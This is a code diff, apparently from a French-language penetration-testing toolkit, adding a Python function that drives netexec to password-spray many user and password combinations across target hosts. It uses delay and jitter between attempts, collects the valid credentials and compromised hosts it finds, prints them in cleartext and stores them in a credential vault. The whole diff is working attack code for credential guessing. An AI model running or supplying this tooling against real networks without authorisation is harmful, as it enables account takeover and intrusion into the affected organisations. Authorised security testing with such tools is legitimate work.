@@ -424,6 +424,85 @@ def build_playbook_suggestions(target, parsed):
     out.sort(key=lambda e: (int(e.get("priority") or 9), e.get("command") or ""))
     return out
 
+def run_spray(targets, users, passwords, protocol="smb", delay=0, jitter=0, out=None, vault_password=None):
+    out = out or (lambda s: (sys.stdout.write(s), sys.stdout.flush()))
+    binary = nxc_binary()
+    if not binary:
+        raise RuntimeError("nxc/netexec introuvable dans le PATH")
+    if isinstance(targets, str):
+        targets = [targets]
+    if isinstance(users, str):
+        users = [users]
+    if isinstance(passwords, str):
+        passwords = [passwords]
+
+    total = len(targets) * len(users) * len(passwords)
+    out(f"[*] Spray {protocol.upper()} : {len(targets)} cible(s), {len(users)} user(s), {len(passwords)} password(s) = {total} tentative(s)\n")
+    if delay:
+        out(f"[*] Délai entre tentatives : {delay}s" + (f" (jitter +/-{jitter}s)" if jitter else "") + "\n")
+
+    all_results = _Parser()
+    attempt = 0
+    interrupted = False
+    for pwd in passwords:
+        if interrupted:
+            break
+        for user in users:
+            if interrupted:
+                break
+            for tgt in targets:
+                attempt += 1
+                nxc_args = [protocol, tgt, "-u", user, "-p", pwd, "--no-bruteforce"]
+                out(f"[{attempt}/{total}] {user}:{pwd[:3]}*** @ {tgt}\n")
+                try:
+                    _rc, output = run_nxc(nxc_args, echo=False)
+                    for line in output.splitlines():
+                        all_results.feed(line)
+                        clean = strip_ansi(line).strip()
+                        if "[+]" in clean:
+                            out(f"  {clean}\n")
+                except KeyboardInterrupt:
+                    out("\n[!] Spray interrompu\n")
+                    interrupted = True
+                    break
+                except Exception as e:
+                    out(f"  [!] erreur: {e}\n")
+                if delay and not interrupted:
+                    actual = delay
+                    if jitter:
+                        import random
+                        actual += random.uniform(-jitter, jitter)
+                        actual = max(0.1, actual)
+                    time.sleep(actual)
+
+    parsed = all_results.result()
+    creds = parsed.get("creds") or []
+    pwned = parsed.get("pwned_hosts") or []
+
+    out(f"\n[*] Spray terminé : {attempt} tentative(s)\n")
+    if creds:
+        out(f"[+] {len(creds)} identifiant(s) valide(s)\n")
+        for c in creds:
+            login = (f"{c['domain']}\\" if c.get("domain") else "") + str(c.get("user") or "")
+            tag = " (Pwn3d!)" if c.get("pwned") else ""
+            out(f"  [+] {login}:{c.get('password') or c.get('hash') or '***'}{tag}\n")
+    if pwned:
+        out(f"[+] Hôte(s) Pwn3d : {', '.join(pwned)}\n")
+
+    if creds:
+        try:
+            entries = vault_entries(parsed)
+            if entries:
+                from . import vault as vaultmod
+                added, updated, _total_v = vaultmod.merge_discovered(entries, password=vault_password)
+                if added or updated:
+                    out(f"[+] Coffre : {added} ajouté(s), {updated} mis à jour\n")
+        except Exception:
+            pass
+
+    return parsed
+
+
 def cred_nxc_args(cred):
     if not isinstance(cred, dict):
         return []
